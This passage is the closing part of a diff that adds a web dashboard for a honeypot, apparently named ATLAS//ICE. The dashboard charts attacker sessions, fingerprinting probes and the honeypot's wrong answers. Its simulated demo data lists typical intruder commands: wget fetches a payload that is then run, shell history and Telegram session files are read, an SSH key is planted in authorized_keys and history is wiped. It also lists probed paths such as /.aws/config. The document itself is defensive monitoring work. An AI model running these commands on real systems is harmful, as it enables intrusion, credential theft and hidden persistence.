+  document.querySelectorAll('#tools [data-p]').forEach(b=>b.setAttribute('aria-pressed',String(g?S.programs[b.dataset.p]===g:b.dataset.p==='all')));
+  const bad=(g?g.print:S.print).cells.reduce((a,c)=>a+c[3],0);
+  $('say').textContent=g?`${keyOf(g)}: ${many(g.visits.length,'visit')} from ${many(g.addr,'address','addresses')}, usually ${many(Math.round(g.usual),'line')} each. ${bad?`We answered wrong ${many(bad,'time')}.`:'No wrong answers.'}`:'Seconds are counted from the first command, because the log does not always show the login. Echoes, loops and filters are left out. Pick a program to see its print alone.';
+  label('spec',`Spectrogram of ${g?keyOf(g):'all programs'}: ${many(M.vs,'visit')}, commands by seconds since the first one. Use the arrow keys to read it.`);
+};
+const pick=k=>{stopSound();SEL=k;HOV=null;build();say();showRead();if(STILL){HEAD=1;drawSpec()}else sweep(900)};
+$('tools').addEventListener('click',e=>{
+  const b=e.target.closest('button');if(!b)return;
+  if(b.id!=='play')return pick(b.dataset.p==='all'?null:keyOf(S.programs[b.dataset.p]));
+  if(AC)return stopSound();
+  AC=new(window.AudioContext||window.webkitAudioContext)();b.textContent='■ Stop';b.setAttribute('aria-pressed','true');sweep(6500,true);
+});
+const drawDays=()=>{
+  const D=S.days,[g,w,h]=fit($('days')),s=w/D.length,mx=Math.max(1,...D.map(d=>d.visits)),every=Math.ceil(58/s);g.textAlign='center';
+  D.forEach((d,i)=>{const x=i*s+3,c=x+s/2-3,n=d.visits?Math.max(1,Math.round(d.visits/mx*12)):0;
+    for(let j=0;j<12;j++){g.fillStyle=j<n?j===n-1?tok('ink'):tok('accent'):tok('track');g.fillRect(x,62-j*4,Math.max(1,s-6),3)}
+    if(d.wrong){g.fillStyle=tok('red');g.font=`700 ${s<34?10:13}px "JetBrains Mono",monospace`;g.fillText((s<34?'':'×')+d.wrong,c,11)}
+    if((D.length-1-i)%every===0){g.fillStyle=tok('dim');g.font='12px "JetBrains Mono",monospace';g.textAlign=i===D.length-1?'right':'center';g.fillText(dayName(d.day),i===D.length-1?w:c,h-10);g.textAlign='center'}});
+  label('days',D.map(d=>`${dayName(d.day)}: ${many(d.visits,'visit')}, ${many(d.wrong,'wrong answer')}`).join('. '));
+};
+const drawPoly=()=>{
+  drawDays();
+  const html=`<button class="pick" data-p="all">All visits <b>${num(S.visits)}</b></button>`+S.programs.map((g,i)=>`<button class="pick" data-p="${i}">${nameOf(g)} <b>${num(g.visits.length)}</b></button>`).join('')+'<button class="pick play" id="play">▶ Listen</button>';
+  if(AC)return; // the new data waits for the end of the sound
+  put('tools',html);build();
+  if(HOV&&(HOV.k>=S.print.rows.length||HOV.x>=M.n))HOV=null;
+  say();if(LIT||STILL){if(HEAD===1)drawSpec()}else{LIT=true;sweep(900)}showRead();
+};
+document.fonts.ready.then(()=>{if(S&&S.state!=='quiet'){drawDays();if(HEAD===1)drawSpec()}});
+let RZ=0;addEventListener('resize',()=>{clearTimeout(RZ);RZ=setTimeout(()=>{if(!S||S.state==='quiet')return;HOV=null;drawDays();if(HEAD===1)drawSpec();showRead()},120)});
+
+const crack=k=>{const[t,c]=SHOW[k.state];return`<div class="crack" style="--c:var(--${c})"><div class="top"><span class="st">${t}</span><code>${esc(k.cmd)}</code><span class="seen">${many(k.addr,'address','addresses')}</span></div><dl><dt>We said</dt><dd class="bad">${esc(k.said)}</dd><dt>But</dt><dd class="ok">${esc(k.should)}</dd><dt>Last seen</dt><dd>${date(k.bad)}${k.state==='waiting'?', before the last update. Nobody has asked again.':k.state==='held'?`, answered well on ${date(k.good)}`:''}</dd></dl></div>`};
+const drawCracks=()=>{
+  const held=S.cracks.filter(k=>k.state==='held'),now=S.cracks.filter(k=>k.state!=='held');
+  put('cracks',(now.map(crack).join('')||nothing('No wrong answers left.'))+(held.length?`<details class="held"><summary>${many(held.length,'crack')} mended: asked again and answered well</summary>${held.map(crack).join('')}</details>`:''));
+};
+const PROBE={battery:['Battery of checks','Many answers compared in one go.'],virt:['Virtual machine?','Hardware names, containers, hypervisor.'],echo:['echo Hi | cat -n','Is there a real shell behind the prompt?'],names:['Honeypot names','Looked for Cowrie, Kippo and the like.'],pass:['A random second password','Got in, then tried nonsense: a real server says no.']};
+const drawProbes=()=>put('probes',S.probes.map(p=>{const[t,s]=PROBE[p.id]||[p.id,''];return`<div class="q"><div class="l"><b>${esc(t)}</b><span>${p.addr?many(p.addr,'address','addresses'):'not seen'}</span></div><div class="bar">${p.on?`<i style="--n:${p.on};background:var(--accent)"></i>`:''}${p.end?`<i style="--n:${p.end};background:var(--violet)"></i>`:''}</div><p>${s}${p.addr?` <span>${num(p.on)} went on, ${num(p.end)} ended there</span>`:''}</p></div>`}).join(''));
+const nameOf=g=>esc(short(g.name||g.open,24));
+const drawWalk=()=>{
+  const G=S.programs,sv=$('walk');
+  if(!G.length){sv.setAttribute('viewBox','0 0 660 60');put('walk','<text x="0" y="30">No program has come four times yet.</text>');label('walk','No data yet');return}
+  const H=G.length*56+12,X=r=>190+Math.min(r,3)*140;sv.setAttribute('viewBox',`0 0 660 ${H+34}`);
+  let h=[[0,'0'],[.5,'half'],[1,'usual'],[2,'2×'],[3,'3× or more']].map(([r,t])=>`<path d="M${X(r)} 10V${H}" stroke="var(--${r===1?'line-control':'line'})"/><text x="${X(r)}" y="${H+22}" text-anchor="middle">${t}</text>`).join('');
+  G.forEach((g,i)=>{
+    const y=40+i*56,seen={};h+=`<text class="v" x="0" y="${y}">${nameOf(g)}<title>${esc(g.open)}</title></text><text x="0" y="${y+16}">usually ${many(Math.round(g.usual),'command')}</text>`;
+    g.visits.forEach(([d,l])=>{const r=l/g.usual,k=Math.round(X(r)/8),c=seen[k]=(seen[k]||0)+1,o=Math.max(-24,Math.min(24,(c%2?-1:1)*Math.floor(c/2)*4.6));
+      h+=`<circle cx="${X(r)}" cy="${y+3+o}" r="3.6" stroke="var(--panel)" fill="var(--${r<.5?'amber':'accent'})" fill-opacity=".85"><title>${dayName(S.days[d].day)}: ${many(l,'command')}</title></circle>`});
+  });
+  put('walk',h);label('walk',G.map(g=>`${g.name||g.open}: ${g.short} of ${g.visits.length} visits cut short`).join('. '));
+};
+const rows=(l,c,note)=>l.map(w=>`<div class="w"><span>${esc(w.name)}${w.leave?'<em>not on Ubuntu either: leave it</em>':note||''}</span><div class="lamps" style="--v:${w.addr/l[0].addr*100}%;--mc:var(--${c})"></div><b>${num(w.addr)}</b></div>`).join('');
+const drawWish=()=>{
+  put('wish',S.wish.length?rows(S.wish,'pink'):nothing('Everything they asked for was there.'));
+  put('web',S.web.length?`<h3>On the web, this week</h3>${rows(S.web,'yellow')}<p class="small" style="margin:8px 0 0">Paths no trap answers yet, by number of requests.</p>`:'');
+};
+const drawBack=()=>{
+  const G=S.programs,D=S.days,sv=$('back');
+  if(!G.length){sv.setAttribute('viewBox','0 0 1160 50');put('back','<text x="0" y="28">No program has come back often enough yet.</text>');label('back','No data yet');return}
+  const w=920/D.length,X=i=>240+i*w;sv.setAttribute('viewBox',`0 0 1160 ${G.length*48+26}`);
+  let h=D.map((d,i)=>`<text x="${X(i)+w/2-4}" y="14" text-anchor="middle">${dayName(d.day)}</text>`).join('');
+  G.forEach((g,r)=>{const y=26+r*48;h+=`<text class="v" x="0" y="${y+17}">${nameOf(g)}<title>${esc(g.open)}</title></text><text x="0" y="${y+33}">${many(g.addr,'address','addresses')}</text>`;
+    D.forEach((_,i)=>{const v=g.visits.filter(z=>z[0]===i),big=v.some(z=>z[1]>=g.usual*2);
+      h+=`<rect x="${X(i)}" y="${y}" width="${w-8}" height="38" fill="${v.length?`color-mix(in srgb,var(--accent) ${Math.min(70,14+v.length*7)}%,var(--tile))`:'var(--tile)'}" stroke="var(--${big?'yellow':'line'})" stroke-width="${big?2:1}"/>${v.length?`<text class="v" x="${X(i)+w/2-4}" y="${y+24}" text-anchor="middle">${v.length}</text>`:''}`})});
+  put('back',h);label('back',G.map(g=>`${g.name||g.open}: ${many(g.visits.length,'visit')} from ${many(g.addr,'address','addresses')}`).join('. '));
+};
+const redraw=()=>{drawSys();const on=S.state!=='quiet';$('decks').hidden=!on;if(!on)return;drawPoly();drawCracks();drawProbes();drawWalk();drawWish();drawBack()};
+
+/* ---------- live ---------- */
+const link=(ok,t)=>{$('stat').textContent=t;$('dot').style.cssText=ok?'':`background:${RD};box-shadow:0 0 10px ${RD}`};
+const got=s=>{S=s;redraw()};
+let DEMO=false,LAST=0;
+const poll=async()=>{
+  if(DEMO)return;
+  try{
+    const r=await fetch('api/cover',{cache:'no-store'});
+    if(r.status===404&&!S)throw 'demo';
+    if(!r.ok)throw 'down';
+    const s=await r.json();LAST=Date.now();link(true,'LIVE');$('labLink').hidden=$('mdeck').hidden=$('pdeck').hidden=false;got(s);
+  }catch(e){
+    // a monitor must never show made-up or old numbers as if they were live
+    if(e==='demo'||location.protocol==='file:'){DEMO=true;link(true,'Demo mode · no node connected');$('note').textContent='Simulated data generated in the page: install ATLAS//ICE on your server to see how the real cover holds.';$('credit').hidden=false;got(demo())}
+    else{link(false,LAST?`Signal lost · last reading ${span((Date.now()-LAST)/1000)} ago`:'No answer from the node · retrying');
+      $('sys').style.setProperty('--c',RD);$('sysT').textContent=LAST?'Signal lost: these numbers are old':'No answer from the node'}
+  }
+};
+let BUSY=false;
+const tick=async()=>{if(BUSY||document.hidden)return;BUSY=true;try{await poll()}finally{BUSY=false}};
+document.addEventListener('visibilitychange',tick);
+
+/* ---------- demo data ---------- */
+const demo=()=>{
+  const now=Date.now()/1000|0,r=Math.random,N=14;
+  const days=Array.from({length:N},(_,i)=>({day:new Date((now-(N-1-i)*86400)*1000).toISOString().slice(0,10),visits:6+(r()*24|0),wrong:i<N-5&&r()<.8?1+r()*11|0:0}));
+  const prog=(name,open,usual,n,addr,k)=>{const visits=Array.from({length:n},()=>[r()*N|0,r()<k?Math.max(1,usual*.3|0):r()<.08?usual*2.4|0:Math.round(usual*(.8+r()*.4))]).sort((a,b)=>a[0]-b[0]);return{name,open,usual,addr,visits,short:visits.filter(v=>v[1]<usual/2).length,long:0}};
+  // every program types its rows in order, at its own pace
+  const rows=[['who','uname -a'],['who','uname -s -v -n -r -m'],['who','cat /etc/os-release'],['who','uptime'],['hw','cat /proc/cpuinfo'],['hw','free -m'],['hw','nproc'],['hw','lspci'],['test','/ip cloud print'],['test','echo Hi | cat -n'],['test','systemd-detect-virt'],['test','wc -c < /proc/meminfo'],['test','stat -c %s /bin/ls'],['rivals',"grep '[Mm]iner'"],['rivals','ps -ef'],['rivals','crontab -l'],['loot','ls -la ~/.local/share/TelegramDesktop/tdata'],['loot','cat ~/.bash_history'],['get','wget http://<ip>/k'],['get','chmod +x k'],['get','./k'],['stay','chattr -ia .ssh'],['stay','mkdir .ssh'],['stay','echo "ssh-rsa … >> .ssh/authorized_keys'],['wipe','unset HISTFILE'],['wipe','history -c'],['rest','']].map(([fam,cmd])=>({fam,cmd}));
+  const edges=[...Array(20).keys(),20,22,24,26,28,30,35,40,45,50,55,60,70,80,90,100,110,120,150,180,210,240,270,300,360,420,480,540,600],col=t=>{let i=0;while(edges[i+1]<=t)i++;return i};
+  const mk=()=>({m:new Map(),left:edges.map(()=>0)}),end=l=>({left:l.left,cells:[...l.m].map(([k,v])=>[k/100|0,k%100,...v]).sort((a,b)=>a[0]-b[0]||a[1]-b[1])}),all=mk();
+  const type=(ls,steps,gap)=>{const v=gap*(.6+r()*.9);let t=0;steps.forEach(k=>{t+=v*(.5+r());const x=col(t|0),bad=(k===11||k===12)&&r()<.5?1:0;ls.forEach(l=>{const c=l.m.get(k*100+x)||[0,0];l.m.set(k*100+x,[c[0]+1,c[1]+bad])})});ls.forEach(l=>{for(let i=0;i<=col(t|0);i++)l.left[i]++})};
+  const print=(p,steps,gap)=>{const l=mk();p.visits.forEach(v=>type([l,all],v[1]<p.usual/2?steps.slice(0,Math.ceil(steps.length/3)):steps,gap));return{...p,print:end(l)}};
+  for(let i=0;i<34;i++)type([all],Array.from({length:3+(r()*22|0)},()=>r()*rows.length|0),1+r()*r()*40);
+  const programs=[print(prog('SSH key planter','cd ~; chattr -ia .ssh; lockr -ia .ssh',24,30,26,.25),[21,22,23,0,3,4,6,5,2,14],1.1),print(prog('System profiler','uname -s -v -n -r -m',38,18,12,.06),[1,0,2,3,4,5,6,7,4,5,10,14,13],2.4),print(prog('Telegram & SIM Scout','/ip cloud print',9,11,10,0),[8,0,3,4,13,14,16,17,9],1.7),print(prog('Battery of checks','echo __SSHB_0__',2,17,15,0),[0,3,10,11,12,5],.3),print(prog('Disk surveyor','uname -s -v -n -r -m',23,9,8,.1),[1,6,5,15,18,19,20,24,25],3.2)];
+  return{state:'holds',now,updated:now-4*86400,open:0,waiting:1,visits:sum(days.map(d=>d.visits)),addr:140,days,
+    cracks:[{id:'a',state:'waiting',cmd:'stat -c %s /bin/ls',said:"stat: cannot statx '%s': No such file or directory",should:'stat reads this as an option, not as a file',addr:6,n:9,first:now-9*86400,bad:now-5*86400,good:0},{id:'b',state:'held',cmd:'while true; do sleep 1; done',said:'while: command not found',should:'while is part of every server',addr:4,n:7,first:now-12*86400,bad:now-8*86400,good:now-2*86400}],
+    probes:[['battery',14,9,6],['virt',22,24,0],['echo',9,0,10],['names',7,6,1],['pass',3,1,2]].map(([id,addr,on,end])=>({id,addr,on,end})),
+    programs,print:{edges,rows,...end(all)},
+    wish:[{name:'lockr',addr:26,leave:true},{name:'/etc/config/simman',addr:10},{name:'nvidia-settings',addr:4}],web:[{name:'/.aws/config',addr:12},{name:'/actuator/env',addr:7}]};
+};
+tick();setInterval(tick,30000);
+</script>
+</body>
+</html>
